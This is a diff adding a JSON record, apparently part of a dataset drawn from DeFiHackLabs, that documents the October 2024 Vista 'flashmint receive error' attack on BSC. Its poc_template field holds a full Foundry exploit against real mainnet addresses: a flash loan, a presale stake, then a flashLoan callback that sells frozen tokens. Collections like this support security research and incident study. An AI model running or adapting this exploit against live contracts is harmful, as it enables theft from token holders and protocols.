@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20241022_vista",
+  "slug": "vista_flashmintreceiv",
+  "vuln_type": "flashmint receive error",
+  "protocol_name": "Vista",
+  "attack_date": "2024-10-22",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vista - flashmint receive error - Lost: $28,000 - Lost: $28,000",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// reason : flashloan will burn the token, but not check the token is freezed or not\n// guy    : https://x.com/TenArmorAlert/status/1848403791881900130\n// tx     : https://app.blocksec.com/explorer/tx/bsc/0x84c385aab658d86b64e132e8db0c092756d5a9331a1131bf05f8214d08efba56\n// total loss : 29k USDT\n\ncontract ContractTest is Test {\n    IWBNB WBNB = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    Uni_Pair_V3 pool = Uni_Pair_V3(0x36696169C63e42cd08ce11f5deeBbCeBae652050);\n    Uni_Pair_V2 pair = Uni_Pair_V2(0x5E901164858d75852EF548B3729f44Dd93209c9c);\n    Uni_Router_V2 router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Router_V3 routerV3 = Uni_Router_V3(0x1b81D678ffb9C0263b24A97847620C99d213eB14);\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 BUSD = IERC20(0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56);\n    IERC20 HYDT = IERC20(0x9810512Be701801954449408966c630595D0cD51);\n    address VISTA = 0x493361D6164093936c86Dcb35Ad03b4C0D032076;\n    uint256 borrow_amount;\n    address presale = 0x7C98b0cEEaFCf5b5B30871362035f728955b328c;\n    address sale = 0xf738de9913bc1e21b1a985bb0E39Db75091263b7;\n\n    function setUp() external {\n        cheats.createSelectFork(\"bsc\", 43_305_237);\n        deal(address(USDT), address(this), 0);\n        // deal(address(WBNB), address(this), 11 ether);\n    }\n\n    function testExploit() external {\n        emit log_named_decimal_uint(\"[Begin] Attacker USDT before exploit\", USDT.balanceOf(address(this)), 18);\n        borrow_amount = 1500 ether;\n        pool.flash(address(this), borrow_amount, 0, \"\");\n        emit log_named_decimal_uint(\"[End] Attacker USDT after exploit\", USDT.balanceOf(address(this)), 18);\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256, /*fee1*/ bytes memory /*data*/ ) public {\n        console.log(\"pancakeV3FlashCallback\");\n        // console.log(USDT.balanceOf(address(this)));\n        swap_token_to_token(address(USDT), address(BUSD), USDT.balanceOf(address(this)));\n        console.log(BUSD.balanceOf(address(this)));\n        BUSD.approve(presale, BUSD.balanceOf(address(this)));\n        (bool success,) = presale.call(\n            abi.encodeWithSignature(\"stake(uint256,address)\", BUSD.balanceOf(address(this)) / 1e18, address(this))\n        );\n        console.log(IERC20(VISTA).balanceOf(address(this)));\n        uint256 amount = IERC20(VISTA).balanceOf(address(this));\n        IERC20(VISTA).approve(address(VISTA), amount);\n        (bool success1,) = VISTA.call(\n            abi.encodeWithSignature(\"flashLoan(address,address,uint256,bytes)\", address(this), VISTA, amount, \"\")\n        );\n        USDT.transfer(address(pool), borrow_amount + fee0);\n    }\n\n    function onFlashLoan(\n        address initiator,\n        address token,\n        uint256 amount,\n        uint256 fee,\n        bytes calldata data\n    ) external returns (bytes32) {\n        (bool success3, bytes memory data) =\n            VISTA.call(abi.encodeWithSignature(\"getFreeBalance(address)\", address(this)));\n        uint256 freeBalance = abi.decode(data, (uint256));\n        IERC20(VISTA).approve(sale, type(uint256).max - 1);\n        (bool success,) = sale.call(\n            abi.encodeWithSignature(\n                \"sell(uint256,address)\", freeBalance * 22_860_000_000_000_000_000 / 1e18 - 1, address(this)\n            )\n        );\n        return keccak256(\"ERC3156FlashBorrower.onFlashLoan\");\n    }\n\n    function swap_token_to_token(address a, address b, uint256 amount) internal {\n        IERC20(a).approve(address(router), amount);\n        address[] memory path = new address[](2);\n        path[0] = address(a);\n        path[1] = address(b);\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(amount, 0, path, address(this), block.timestamp);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-10/VISTA_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$28,000"
+  }
+}
